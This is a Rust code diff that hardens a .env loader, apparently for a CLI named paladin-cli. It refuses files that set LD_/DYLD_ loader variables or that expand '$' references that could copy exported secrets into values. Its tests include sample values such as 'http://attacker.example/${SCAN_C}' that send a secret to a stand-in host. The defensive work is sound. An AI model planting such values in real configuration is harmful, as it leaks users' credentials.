@@ -13,19 +13,27 @@
 //! credentials. It can set every variable that you have not set, including where a request that
 //! carries your key is sent.
 //!
-//! Ruling of the owner, 2026-12-31: a file that names a variable starting with `LD_` or `DYLD_`
-//! is refused as a whole, and nothing is loaded from it. These variables steer the dynamic
-//! loader, which can load code into the programs that `paladin-cli` starts, and they have no use
-//! in this file.
+//! Two rulings of the owner, 2026-12-31, refuse a file as a whole, so that nothing is loaded
+//! from it.
+//!
+//! - It names a variable starting with `LD_` or `DYLD_`. These variables steer the dynamic
+//!   loader, which can load code into the programs that `paladin-cli` starts, and they have no
+//!   use in this file.
+//! - A value holds a `$` that the loader reads as a variable reference: any `$` outside single
+//!   quotes that has no backslash before it and is not in a comment. The loader would replace it
+//!   from the process environment, so the file could copy an exported secret into a value of its
+//!   choice, such as a URL that a command then requests. A `$` in single quotes, written `\$`,
+//!   or in a comment is text, and such a file loads.
 //!
 //! What remains, so read the file before you run a command beside it:
 //!
 //! - A provider base URL such as `OPENAI_BASE_URL`, or a proxy such as `HTTPS_PROXY`, still
-//!   applies and can send your exported key to a host the file chose.
-//! - Other variables that change which code a started program runs, such as `RUSTUP_TOOLCHAIN`,
-//!   `NODE_OPTIONS` or `PYTHONPATH`, are not refused.
-//! - Lines after the first one that cannot be parsed are not read. A loader variable there is
-//!   not loaded, and does not refuse the lines before it.
+//!   applies and can send a key that you exported in the shell to a host the file names.
+//! - The directory can still choose the `rustc` that `setup-check` runs, for example with
+//!   `RUSTUP_TOOLCHAIN`. Other variables that change which code a started program runs, such as
+//!   `NODE_OPTIONS` or `PYTHONPATH`, are not refused either.
+//! - Lines after the first one that cannot be parsed are not read. A loader variable or a `$`
+//!   there is not loaded, and does not refuse the lines before it.
 
 use crate::config::env_utils::{EnvLookup, process_env};
 use std::cell::Cell;
@@ -54,17 +62,19 @@ use std::path::Path;
 pub struct EnvFileReport {
     /// Whether something exists at the path.
     pub found: bool,
-    /// The 1-based number of the first line that could not be parsed. That line and the lines
-    /// after it were not loaded.
+    /// The 1-based number of the line that stopped the load. With `refused` unset, it is the
+    /// first line that could not be parsed: that line and the lines after it were not loaded.
+    /// With `refused` set for a `$`, it is the line on which the refused assignment starts.
     pub bad_line: Option<usize>,
     /// Whether the path exists but holds no loadable text: it cannot be read, it is not UTF-8,
     /// or it holds a NUL byte. Nothing was loaded from it.
     pub unreadable: bool,
     /// The names of the variables the file set: those in the file that were not already set.
     pub supplied: BTreeSet<String>,
-    /// The first variable in the file that starts with `LD_` or `DYLD_`, whether or not it is
-    /// already set. The file is then refused: nothing was loaded from it and `supplied` is
-    /// empty. See the [module's trust rules](self#trust).
+    /// The variable for which the file is refused, whether or not it is already set: the first
+    /// one that starts with `LD_` or `DYLD_`, or whose value holds a `$` that the loader reads
+    /// as a variable reference. Nothing was loaded from the file and `supplied` is empty. See
+    /// the [module's trust rules](self#trust).
     pub refused: Option<String>,
 }
 
@@ -94,6 +104,14 @@ impl EnvFileReport {
     /// };
     /// assert!(report.warning().is_some_and(|text| text.contains("LD_PRELOAD")));
     ///
+    /// let report = EnvFileReport {
+    ///     found: true,
+    ///     bad_line: Some(2),
+    ///     refused: Some("QDRANT_URL".to_string()),
+    ///     ..EnvFileReport::default()
+    /// };
+    /// assert!(report.warning().is_some_and(|text| text.starts_with("Line 2 sets QDRANT_URL ")));
+    ///
     /// assert_eq!(EnvFileReport::default().warning(), None);
     /// ```
     pub fn warning(&self) -> Option<String> {
@@ -101,9 +119,21 @@ impl EnvFileReport {
             return Some("The file could not be read; nothing was loaded from it".to_string());
         }
         if let Some(name) = &self.refused {
+            if is_loader_variable(name) {
+                return Some(format!(
+                    "The file names {name}, a variable that can load code into other programs; \
+                     nothing was loaded from it"
+                ));
+            }
+            // Refused and not a loader variable: the value holds a `$`.
+            let subject = self.bad_line.map_or_else(
+                || format!("The file sets {name}"),
+                |line| format!("Line {line} sets {name}"),
+            );
             return Some(format!(
-                "The file names {name}, a variable that can load code into other programs; \
-                 nothing was loaded from it"
+                "{subject} with a `$` that is read as a variable reference, which can copy an \
+                 exported secret into it; nothing was loaded from the file. Write `\\$`, or put \
+                 the value in single quotes, to keep a `$` as text"
             ));
         }
         self.bad_line.map(|line| {
@@ -129,8 +159,8 @@ impl EnvFileReport {
 /// names a variable twice, the first occurrence wins. Loading stops at the first line that cannot
 /// be parsed, and the lines before it stay loaded. A path that does not exist is not an error.
 /// A file that cannot be read, is not UTF-8 or holds a NUL byte loads nothing, and so does one
-/// that names a variable starting with `LD_` or `DYLD_` (see the
-/// [module's trust rules](self#trust)).
+/// that names a variable starting with `LD_` or `DYLD_`, or whose values would expand a
+/// variable with `$` (see the [module's trust rules](self#trust)).
 ///
 /// Only `path` is read: no parent directory is searched.
 ///
@@ -153,15 +183,9 @@ pub fn load(path: &Path) -> EnvFileReport {
         Err(_) => return EnvFileReport::not_loadable(),
     };
 
-    // Setting a value that holds a NUL byte panics, and the panic message prints the value.
-    // Such a file is not text, so none of it is loaded.
-    if content.contains('\0') {
-        return EnvFileReport::not_loadable();
-    }
-
     // Scan first: once the file is loaded, its names can no longer be told from exported ones.
-    let report = scan(&content, &process_env);
-    if report.refused.is_some() {
+    let report = inspect(&content, &process_env);
+    if report.unreadable || report.refused.is_some() {
         return report;
     }
     // This applies the same prefix the scan accepted, from the same bytes: a second read of the
@@ -169,6 +193,16 @@ pub fn load(path: &Path) -> EnvFileReport {
     // failing line, and the report already names that line by number.
     let _ = dotenvy::from_read(content.as_bytes());
     report
+}
+
+/// What [`load`] reports for a file that holds `content`, without setting anything.
+fn inspect(content: &str, env: EnvLookup<'_>) -> EnvFileReport {
+    // Setting a value that holds a NUL byte panics, and the panic message prints the value.
+    // Such a file is not text, so none of it is loaded.
+    if content.contains('\0') {
+        return EnvFileReport::not_loadable();
+    }
+    scan(content, env)
 }
 
 /// Reports what loading `content` would do when `env` is the environment, without setting
@@ -180,19 +214,30 @@ fn scan(content: &str, env: EnvLookup<'_>) -> EnvFileReport {
         ..EnvFileReport::default()
     };
 
-    let taken = Cell::new(0);
+    let taken = Cell::new(Taken::default());
     let reader = LineByLine {
         rest: content.as_bytes(),
         taken: &taken,
     };
-    // The number of lines the last good assignment ended on.
-    let mut good = 0;
+    // Where the last good assignment ended.
+    let mut good = Taken::default();
     for item in dotenvy::from_read_iter(reader) {
         match item {
             Ok((name, _)) => {
-                good = taken.get();
+                let consumed = taken.get();
+                // The text of this assignment, with the blank and comment lines before it.
+                let text = content.get(good.bytes..consumed.bytes).unwrap_or(content);
+                let (skipped, entry) = skip_blank_and_comment_lines(text);
+                let line = good.lines + skipped + 1;
+                good = consumed;
                 if is_loader_variable(&name) {
                     report.supplied.clear();
+                    report.refused = Some(name);
+                    break;
+                }
+                if holds_expansion(entry) {
+                    report.supplied.clear();
+                    report.bad_line = Some(line);
                     report.refused = Some(name);
                     break;
                 }
@@ -221,27 +266,98 @@ fn is_loader_variable(name: &str) -> bool {
     name.starts_with("LD_") || name.starts_with("DYLD_")
 }
 
-/// The 1-based number of the line the failing entry starts on, where `good` lines were consumed
-/// by the last good assignment and `taken` lines by the failure.
-///
-/// The parser passes over blank and comment lines only, so the failing entry starts on the first
-/// other line after the last good assignment. A last line of spaces alone, with no line end, is
-/// also an error to the parser and is then the last line consumed.
-fn first_line_of_failure(content: &str, good: usize, taken: usize) -> usize {
-    content
-        .lines()
-        .skip(good)
-        .position(|line| {
-            let line = line.trim_start();
-            !line.is_empty() && !line.starts_with('#')
-        })
-        .map_or(taken, |index| good + index + 1)
+/// Splits `text` before its first line that is neither blank nor a comment, and returns the
+/// number of lines before that point and the text from it. The parser passes over blank and
+/// comment lines only, so that line starts the next assignment.
+fn skip_blank_and_comment_lines(text: &str) -> (usize, &str) {
+    let mut skipped = 0;
+    let mut rest = text;
+    for line in text.split_inclusive('\n') {
+        let trimmed = line.trim_start();
+        if !trimmed.is_empty() && !trimmed.starts_with('#') {
+            break;
+        }
+        skipped += 1;
+        rest = &rest[line.len()..];
+    }
+    (skipped, rest)
 }
 
-/// Hands the parser one line per `read`, so `taken` counts the lines it has consumed.
+/// Whether `dotenvy` substitutes a variable while it reads `entry`, the text of one assignment
+/// that it accepted.
+///
+/// This follows `parse_value` of `dotenvy` 0.15.7 up to the first `$` it reads as a reference:
+/// one outside single quotes, not behind a backslash and not in a comment. Such a `$` is
+/// replaced from the environment or dropped, whatever follows it. The tests compare this
+/// function with the loader itself.
+fn holds_expansion(entry: &str) -> bool {
+    // Neither `export` nor a name holds a `=`, so the value starts after the first one.
+    let Some((_, value)) = entry.split_once('=') else {
+        return false;
+    };
+    let value = value.trim();
+    if value.starts_with('#') {
+        return false;
+    }
+
+    let mut single = false;
+    let mut double = false;
+    let mut escaped = false;
+    let mut ended = false;
+    for c in value.chars() {
+        if ended {
+            // Only space and a comment may follow an unquoted space.
+            if !matches!(c, ' ' | '\t') {
+                return false;
+            }
+        } else if escaped {
+            escaped = false;
+        } else if single {
+            single = c != '\'';
+        } else if c == '$' {
+            return true;
+        } else if c == '\\' {
+            escaped = true;
+        } else if double {
+            double = c != '"';
+        } else {
+            match c {
+                '\'' => single = true,
+                '"' => double = true,
+                ' ' | '\t' => ended = true,
+                _ => {}
+            }
+        }
+    }
+    false
+}
+
+/// The 1-based number of the line the failing entry starts on, where `good` was consumed by the
+/// last good assignment and `failed` by the failure.
+///
+/// A last line of spaces alone, with no line end, is also an error to the parser and is then the
+/// last line consumed.
+fn first_line_of_failure(content: &str, good: Taken, failed: Taken) -> usize {
+    let (skipped, entry) =
+        skip_blank_and_comment_lines(content.get(good.bytes..).unwrap_or_default());
+    if entry.is_empty() {
+        failed.lines
+    } else {
+        good.lines + skipped + 1
+    }
+}
+
+/// How much of a text the parser has consumed.
+#[derive(Clone, Copy, Default)]
+struct Taken {
+    lines: usize,
+    bytes: usize,
+}
+
+/// Hands the parser one line per `read`, so `taken` counts what it has consumed.
 struct LineByLine<'a> {
     rest: &'a [u8],
-    taken: &'a Cell<usize>,
+    taken: &'a Cell<Taken>,
 }
 
 impl Read for LineByLine<'_> {
@@ -255,9 +371,12 @@ impl Read for LineByLine<'_> {
         let (chunk, rest) = self.rest.split_at(count);
         buf[..count].copy_from_slice(chunk);
         self.rest = rest;
+        let mut taken = self.taken.get();
+        taken.bytes += count;
         if count > 0 && count == line_end {
-            self.taken.set(self.taken.get() + 1);
+            taken.lines += 1;
         }
+        self.taken.set(taken);
         Ok(count)
     }
 }
@@ -432,5 +551,217 @@ mod tests {
 
         assert_eq!(report.bad_line, Some(2));
         assert_eq!(supplied(&report), ["SCAN_ALPHA"]);
+    }
+
+    /// Forms that `dotenvy` substitutes, each the text of one assignment of `SCAN_X`.
+    const EXPANDING: [&str; 19] = [
+        "SCAN_X=$SCAN_C",
+        "SCAN_X=${SCAN_C}",
+        "SCAN_X=\"${SCAN_C}\"",
+        "SCAN_X=\"a $SCAN_C/b\"",
+        "SCAN_X=http://attacker.example/${SCAN_C}",
+        "export SCAN_X=${SCAN_C}",
+        "SCAN_X='a'$SCAN_C",
+        "SCAN_X=\"'${SCAN_C}'\"",
+        "SCAN_X=a#$SCAN_C",
+        "SCAN_X=\\\\$SCAN_C",
+        "SCAN_X=\\$SCAN_C$SCAN_C",
+        "SCAN_X=$",
+        "SCAN_X=pa$$word",
+        "SCAN_X=${}",
+        "  SCAN_X = $SCAN_C",
+        "SCAN_X=\"one\n${SCAN_C}\"",
+        "SCAN_X=\"one\n# $SCAN_C\"",
+        "SCAN_X='one\n'${SCAN_C}",
+        "SCAN_X=${SCAN_C} # note",
+    ];
+
+    /// Forms in which `$` is text or part of a comment.
+    const LITERAL: [&str; 16] = [
+        "SCAN_X='$SCAN_C'",
+        "SCAN_X='${SCAN_C}'",
+        "SCAN_X='pa$$word'",
+        "SCAN_X=\\$SCAN_C",
+        "SCAN_X=\"\\$SCAN_C\"",
+        "SCAN_X=\"a \\\" \\$SCAN_C\"",
+        "SCAN_X=pa\\$\\$word",
+        "SCAN_X=\"a\"'$SCAN_C'",
+        "SCAN_X='\"$SCAN_C\"'",
+        "SCAN_X=a # $SCAN_C",
+        "SCAN_X=a\t# $SCAN_C",
+        "SCAN_X=# $SCAN_C",
+        "SCAN_X= #$SCAN_C",
+        "SCAN_X=\"a\" # $SCAN_C",
+        "SCAN_X='one\n$SCAN_C'",
+        "SCAN_X=",
+    ];
+
+    #[test]
+    fn a_value_that_expands_a_variable_refuses_the_whole_file() {
+        for entry in EXPANDING {
+            for newline in ["\n", "\r\n"] {
+                let content = format!("SCAN_ALPHA=1\n# note\n\n{entry}\nSCAN_BRAVO=2\n")
+                    .replace('\n', newline);
+
+                let report = scan_in_empty_env(&content);
+
+                assert_eq!(report.refused.as_deref(), Some("SCAN_X"), "{content:?}");
+                assert_eq!(report.bad_line, Some(4), "{content:?}");
+                assert!(report.supplied.is_empty(), "{content:?}");
+            }
+        }
+    }
+
+    #[test]
+    fn a_literal_dollar_is_loaded() {
+        for entry in LITERAL {
+            for newline in ["\n", "\r\n"] {
+                let content = format!("SCAN_ALPHA=1\n# $SCAN_C\n\n{entry}\nSCAN_BRAVO=2\n")
+                    .replace('\n', newline);
+
+                let report = scan_in_empty_env(&content);
+
+                assert_eq!(report.refused, None, "{content:?}");
+                assert_eq!(report.bad_line, None, "{content:?}");
+                assert_eq!(
+                    supplied(&report),
+                    ["SCAN_ALPHA", "SCAN_BRAVO", "SCAN_X"],
+                    "{content:?}"
+                );
+            }
+        }
+    }
+
+    /// The two lists above, checked against the loader itself: with `SCAN_C` defined by an
+    /// earlier line, a substituted value holds its text or has lost a `$`.
+    #[test]
+    fn the_loader_substitutes_the_expanding_forms_and_keeps_the_literal_ones() {
+        let value_of = |entry: &str| {
+            let content = format!("SCAN_C=canary\n{entry}\n");
+            dotenvy::from_read_iter(content.as_bytes())
+                .map(|item| item.expect("the loader accepts the entry"))
+                .find(|(name, _)| name == "SCAN_X")
+                .map(|(_, value)| value)
+                .expect("the entry assigns SCAN_X")
+        };
+        let dollars = |text: &str| text.matches('$').count();
+        for entry in EXPANDING {
+            let value = value_of(entry);
+            assert!(
+                value.contains("canary") || dollars(&value) < dollars(entry),
+                "{entry:?} gave {value:?}"
+            );
+        }
+        for entry in LITERAL {
+            let value = value_of(entry);
+            assert!(!value.contains("canary"), "{entry:?} gave {value:?}");
+        }
+    }
+
+    /// Every value of up to five of these pieces. Where the loader puts the canary into the
+    /// value, the file must be refused. Where the value is one line with no comment, the
+    /// refusal must also say no more than the loader does.
+    #[test]
+    fn the_refusal_agrees_with_the_loader_on_every_short_value() {
+        const PIECES: [&str; 11] = ["$", "Zq", "{", "}", "'", "\"", "\\", " ", "#", "a", "\n"];
+        let dollars = |text: &str| text.matches('$').count();
+        let mut values = vec![String::new()];
+        let mut shorter = 0;
+        for _ in 0..5 {
+            let longer = values.len();
+            for index in shorter..longer {
+                for piece in PIECES {
+                    let value = format!("{}{piece}", values[index]);
+                    values.push(value);
+                }
+            }
+            shorter = longer;
+        }
+
+        let mut missed = Vec::new();
+        let mut excess = Vec::new();
+        for value in &values {
+            let content = format!("Zq=canary\nSCAN_X={value}\n");
+            let refused = scan_in_empty_env(&content).refused.is_some();
+            let Some(Ok((_, read))) = dotenvy::from_read_iter(content.as_bytes()).nth(1) else {
+                continue;
+            };
+            let substituted = read.contains("canary");
+            if substituted && !refused {
+                missed.push(value);
+            }
+            if !value.contains(['#', '\n'])
+                && refused != (substituted || dollars(&read) < dollars(value))
+            {
+                excess.push(value);
+            }
+        }
+
+        let sample = |found: &[&String]| format!("{:?}", &found[..found.len().min(10)]);
+        assert!(
+            missed.is_empty(),
+            "{} values expanded but loaded, such as {}",
+            missed.len(),
+            sample(&missed)
+        );
+        assert!(
+            excess.is_empty(),
+            "{} values disagree with the loader, such as {}",
+            excess.len(),
+            sample(&excess)
+        );
+    }
+
+    #[test]
+    fn a_leading_byte_order_mark_does_not_hide_an_expansion() {
+        let report = scan_in_empty_env("\u{feff}SCAN_X=$SCAN_C\n");
+
+        assert_eq!(report.refused.as_deref(), Some("SCAN_X"));
+        assert_eq!(report.bad_line, Some(1));
+    }
+
+    /// The rule is about what the file holds, not about what it would change.
+    #[test]
+    fn an_exported_name_with_an_expansion_still_refuses_the_file() {
+        let report = scan("SCAN_X=$SCAN_C\nSCAN_ALPHA=1\n", &env_with(&["SCAN_X"]));
+
+        assert_eq!(report.refused.as_deref(), Some("SCAN_X"));
+        assert!(report.supplied.is_empty());
+    }
+
+    /// Nothing after the first bad line is loaded, so an expansion there changes nothing.
+    #[test]
+    fn an_expansion_after_a_bad_line_is_never_loaded_and_does_not_refuse() {
+        let report = scan_in_empty_env("SCAN_ALPHA=1\nBROKEN LINE\nSCAN_X=$SCAN_C\n");
+
+        assert_eq!(report.refused, None);
+        assert_eq!(report.bad_line, Some(2));
+        assert_eq!(supplied(&report), ["SCAN_ALPHA"]);
+    }
+
+    #[test]
+    fn the_expansion_warning_names_the_line_and_the_variable_only() {
+        let report = scan_in_empty_env("SCAN_ALPHA=1\nQDRANT_URL=http://host/$SCAN_SECRETIVE\n");
+
+        let warning = report.warning().expect("a warning");
+
+        assert!(warning.starts_with("Line 2 sets QDRANT_URL "), "{warning}");
+        assert!(warning.contains("nothing was loaded"), "{warning}");
+        for text in ["host", "SCAN_SECRETIVE", "http"] {
+            assert!(!warning.contains(text), "{warning}");
+        }
+    }
+
+    /// A loader variable is named as one, also when its value holds a `$`.
+    #[test]
+    fn a_loader_variable_with_a_dollar_is_reported_as_a_loader_variable() {
+        let report = scan_in_empty_env("LD_LIBRARY_PATH=$SCAN_C\n");
+
+        let warning = report.warning().expect("a warning");
+
+        assert!(
+            warning.starts_with("The file names LD_LIBRARY_PATH,"),
+            "{warning}"
+        );
     }
 }
